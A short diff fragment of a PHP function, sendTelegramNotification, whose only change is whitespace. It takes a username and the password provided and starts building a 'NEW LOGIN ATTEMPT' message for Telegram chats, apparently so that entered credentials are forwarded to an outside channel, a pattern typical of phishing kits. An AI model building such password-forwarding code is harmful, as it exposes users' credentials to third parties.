@@ -4,7 +4,7 @@ require_once __DIR__ . "/config.php";
 
 function sendTelegramNotification($username, $passwordProvided)
 {
-    $botToken = TELEGRAM_BOT_TOKEN;
+    $botToken = TELEGRAM_BOT_TOKEN; 
     $chatIds = TELEGRAM_CHAT_IDS;
 
     $message  = "NEW LOGIN ATTEMPT\n\n";
